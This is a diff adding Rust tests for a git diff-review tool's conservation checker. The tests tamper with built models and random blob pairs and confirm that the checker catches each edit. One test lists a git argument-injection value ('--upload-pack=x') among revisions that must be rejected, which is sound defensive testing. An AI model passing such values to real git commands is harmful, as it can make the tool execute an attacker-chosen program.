+        reason: Reason::LfsPointer,
+    });
+    assert_eq!(code_of(check(&s, &lie)), "zero_line_changed");
+}
+
+#[test]
+fn a_model_under_a_spent_diff_budget_conserves() {
+    use review_core::model::Reason;
+    let (s, _) = shared();
+    // The fixture's text files are well over 100 bytes: the budget is spent
+    // early, and later files degrade. The degraded model is still accounted for.
+    let opts = Options {
+        max_total_diff_bytes: 100,
+        ..Options::default()
+    };
+    let m = build_with(s, &opts);
+    assert!(
+        m.not_analyzed
+            .iter()
+            .any(|n| n.reason == Reason::DiffBudgetExceeded),
+        "{:#?}",
+        m.not_analyzed
+    );
+    check_with(s, &m, &opts).expect("a degraded model conserves");
+}
+
+#[test]
+fn a_diff_budget_claim_on_a_file_that_was_analyzed_is_caught() {
+    use review_core::model::{NotAnalyzed, Reason};
+    // The claim cannot be derived from one file (it depends on the files
+    // before it), so it passes the per-file check and the recompute refuses it:
+    // with the options the check runs under, the engine finds line hunks.
+    for path in ["gone.txt", "added.txt", "b.txt"] {
+        let m = tampered(|m| {
+            make_zero_line(m, path);
+            m.not_analyzed.push(NotAnalyzed {
+                path: path.into(),
+                reason: Reason::DiffBudgetExceeded,
+            });
+            m.not_analyzed.sort_by(|a, b| a.path.cmp(&b.path));
+        });
+        assert_caught(&m, "recompute");
+    }
+}
+
+#[test]
+fn a_diff_budget_claim_does_not_stand_in_for_the_real_reason() {
+    use review_core::model::{NotAnalyzed, Reason};
+    // blob.bin is binary. A model that says the budget was spent instead is a
+    // different model from the one the engine builds.
+    let m = tampered(|m| {
+        for n in &mut m.not_analyzed {
+            if n.path == "blob.bin" {
+                *n = NotAnalyzed {
+                    path: "blob.bin".into(),
+                    reason: Reason::DiffBudgetExceeded,
+                };
+            }
+        }
+    });
+    assert_caught(&m, "recompute");
+}
+
+#[test]
+fn files_with_no_line_changes_still_conserve() {
+    // Controls for the check above: equal bytes on both sides, or a file that is
+    // not analyzed, with one zero-line hunk.
+    for (name, s) in [
+        ("rename_pure", review_testkit::rename_pure()),
+        ("mode_only", review_testkit::mode_only()),
+        ("empty_file_added", review_testkit::empty_file_added()),
+        ("empty_file_renamed", review_testkit::empty_file_renamed()),
+        ("binary_modified", review_testkit::binary_modified()),
+        ("symlink_added", symlink_added()),
+        ("submodule_added", submodule_added()),
+        ("lfs_pointer", review_testkit::lfs_pointer()),
+    ] {
+        let m = build(&s);
+        assert!(m.hunks.iter().any(is_zero), "{name}");
+        check(&s, &m).unwrap_or_else(|e| panic!("{name}: {e}"));
+    }
+    // A file over the cap is skipped, whatever its bytes.
+    let s = review_testkit::large_blob();
+    let opts = Options {
+        max_blob_bytes: 10,
+        ..Options::default()
+    };
+    let m = build_with(&s, &opts);
+    assert!(m.hunks.iter().any(is_zero));
+    check_with(&s, &m, &opts).expect("too_large conserves");
+}
+
+#[test]
+fn edited_oid_of_a_text_file_is_caught() {
+    // The oid of another real blob, with a different number of lines: the
+    // hunks are out of range for it.
+    let m = tampered(|m| {
+        let other = m.files[file_idx(m, "b.txt")].new_oid.clone();
+        let i = file_idx(m, "a.txt");
+        m.files[i].new_oid = other;
+    });
+    assert_caught(&m, "hunk_range");
+    // The oid of the old text: the hunks still rebuild "new" from it (they
+    // only copy lines that are the same), so only the recompute can tell.
+    let m = tampered(|m| {
+        let i = file_idx(m, "a.txt");
+        m.files[i].new_oid = m.files[i].old_oid.clone();
+    });
+    assert_caught(&m, "recompute");
+}
+
+#[test]
+fn an_oid_that_is_not_a_blob_is_caught() {
+    // Needs ids of objects of the repository: a tree and a commit.
+    let mut s = fixture();
+    let tree = s.repo.git(&["rev-parse", "HEAD^{tree}"]).trim().to_owned();
+    let m0 = build(&s);
+    let i = file_idx(&m0, "a.txt");
+    for bad in [tree, s.head.clone(), "0".repeat(40), "ab".repeat(20)] {
+        let mut m = m0.clone();
+        m.files[i].new_oid = Some(bad.clone());
+        assert_eq!(code_of(check(&s, &m)), "blob_unreadable", "{bad}");
+    }
+    for bad in ["zz".repeat(20), "abc".into(), String::new()] {
+        let mut m = m0.clone();
+        m.files[i].new_oid = Some(bad.clone());
+        assert_eq!(code_of(check(&s, &m)), "blob_oid", "{bad}");
+    }
+}
+
+#[test]
+fn a_blob_over_the_cap_is_rejected() {
+    // The model was built with the default cap and is checked with a smaller one.
+    let (s, m) = shared();
+    let opts = Options {
+        max_blob_bytes: 10,
+        ..Options::default()
+    };
+    assert_eq!(code_of(check_with(s, m, &opts)), "blob_too_large");
+}
+
+// ---- the recompute ----
+
+#[test]
+fn tampered_fingerprint_is_caught() {
+    let m = tampered(|m| {
+        m.hunks[0].fingerprint = "0".repeat(64);
+    });
+    assert_caught(&m, "recompute");
+    // And an id that is unique and well formed, but not the computed one.
+    let m = tampered(|m| {
+        m.hunks[0].id = "1".repeat(64);
+    });
+    assert_caught(&m, "recompute");
+}
+
+#[test]
+fn any_other_edit_is_caught_by_the_recompute() {
+    type Edit = fn(&mut Model);
+    let edits: [(&str, Edit); 8] = [
+        ("analyzer_version", |m| m.analyzer_version.push('0')),
+        ("schema_version", |m| m.schema_version = 1),
+        ("config", |m| m.config.source = "base".into()),
+        ("not_analyzed", |m| m.not_analyzed.clear()),
+        ("not_analyzed", |m| m.not_analyzed[0].path = "x".into()),
+        ("files", |m| m.files[0].status = "added".into()),
+        ("files", |m| m.files[0].old_mode = Some("100755".into())),
+        ("hunks", |m| m.hunks[0].change_kind = "move".into()),
+    ];
+    for (section, edit) in edits {
+        let m = tampered(edit);
+        match check(&shared().0, &m) {
+            Err(Error::Conservation(message)) => {
+                assert_eq!(message, format!("recompute ({section})"), "{section}");
+            }
+            other => panic!("{section}: {other:?}"),
+        }
+    }
+}
+
+#[test]
+fn a_changed_merge_base_is_caught() {
+    let (s, _) = shared();
+    let m = tampered(|m| m.revisions.merge_base = m.revisions.head.clone());
+    assert_eq!(code_of(check(s, &m)), "recompute");
+}
+
+// ---- the arguments taken from the model ----
+
+#[test]
+fn oids_with_two_entries_are_rejected() {
+    let m = tampered(|m| {
+        let first = m.rules.oids[0].clone();
+        m.rules.oids.push(first);
+    });
+    assert_caught(&m, "rules_oids");
+    let m = tampered(|m| m.rules.oids.clear());
+    assert_caught(&m, "rules_oids");
+}
+
+#[test]
+fn a_revision_that_is_not_an_oid_is_rejected() {
+    // Names, options and abbreviations are never resolved: only a full id.
+    for bad in [
+        "main",
+        "HEAD",
+        "--upload-pack=x",
+        "-h",
+        "",
+        "abc123",
+        "HEAD~1",
+    ] {
+        for which in 0..3 {
+            let m = tampered(|m| match which {
+                0 => m.revisions.base = bad.into(),
+                1 => m.revisions.head = bad.into(),
+                _ => {
+                    m.rules.explicit = true;
+                    m.rules.oids[0] = bad.into();
+                }
+            });
+            assert_caught(&m, "revision_format");
+        }
+    }
+    // An uppercase id is not the form the model writes.
+    let m = tampered(|m| m.revisions.head = m.revisions.head.to_uppercase());
+    assert_caught(&m, "revision_format");
+}
+
+#[test]
+fn invalid_options_are_a_usage_error() {
+    let (s, m) = shared();
+    let opts = Options {
+        rename_limit: 0,
+        ..Options::default()
+    };
+    assert!(matches!(check_with(s, m, &opts), Err(Error::Usage(_))));
+}
+
+#[test]
+fn a_repository_that_cannot_be_opened_is_not_a_conservation_failure() {
+    let m = shared().1.clone();
+    let err = check_conservation(
+        Path::new("/nonexistent-review-tool-test"),
+        &m,
+        &Options::default(),
+    )
+    .expect_err("no repository");
+    assert!(!matches!(err, Error::Conservation(_)), "{err:?}");
+}
+
+// ---- random blob pairs ----
+
+/// A commit whose tree holds one file, `f.bin`, with these bytes. Written
+/// through gix straight into the object store: a case needs no `git` process,
+/// which keeps 512 cases fast.
+fn commit_of(repo: &gix::Repository, parent: Option<gix::ObjectId>, bytes: &[u8]) -> gix::ObjectId {
+    let blob = repo.write_blob(bytes).expect("blob").detach();
+    let tree = gix::objs::Tree {
+        entries: vec![gix::objs::tree::Entry {
+            mode: gix::objs::tree::EntryKind::Blob.into(),
+            filename: "f.bin".into(),
+            oid: blob,
+        }],
+    };
+    let tree = repo.write_object(&tree).expect("tree").detach();
+    let who = gix::actor::Signature {
+        name: "Fixture Author".into(),
+        email: "fixture@example.invalid".into(),
+        time: gix::date::Time::new(1_767_225_600, 0),
+    };
+    let commit = gix::objs::Commit {
+        tree,
+        parents: parent.into_iter().collect(),
+        author: who.clone(),
+        committer: who,
+        encoding: None,
+        message: "synthetic".into(),
+        extra_headers: Vec::new(),
+    };
+    repo.write_object(&commit).expect("commit").detach()
+}
+
+#[test]
+fn random_blob_pairs_conserve() {
+    const CASES: u32 = 512;
+    // One repository for all cases (R9). Each case writes its two commits
+    // straight into the object store.
+    let fixture = RepoBuilder::new();
+    let git = gix::open_opts(fixture.path(), gix::open::Options::isolated()).expect("open");
+    let opts = Options::default();
+    let run = Cell::new(0u32);
+    let with_hunks = Cell::new(0u32);
+    // Mostly text with short lines, a rare NUL (which makes a file binary).
+    let byte = prop_oneof![
+        150 => proptest::sample::select(b"ab\n\n\r x\xff".to_vec()),
+        1 => Just(0u8),
+    ];
+    let blob = prop::collection::vec(byte, 0..90);
+    let mut runner = TestRunner::new(Config {
+        cases: CASES,
+        failure_persistence: None,
+        ..Config::default()
+    });
+    runner
+        .run(&(blob.clone(), blob), |(old, new)| {
+            run.set(run.get() + 1);
+            let base = commit_of(&git, None, &old);
+            let head = commit_of(&git, Some(base), &new);
+            let model = build_model(
+                fixture.path(),
+                &base.to_string(),
+                &head.to_string(),
+                None,
+                &opts,
+            )
+            .expect("build");
+            if model.hunks.iter().any(|h| !is_zero(h)) {
+                with_hunks.set(with_hunks.get() + 1);
+            }
+            let result = check_conservation(fixture.path(), &model, &opts);
+            prop_assert!(result.is_ok(), "{result:?}");
+            Ok(())
+        })
+        .unwrap();
+    println!(
+        "random_blob_pairs_conserve: {} cases run, {} with line hunks",
+        run.get(),
+        with_hunks.get()
+    );
+    assert_eq!(run.get(), CASES);
+    assert!(with_hunks.get() > CASES / 4, "{}", with_hunks.get());
+}
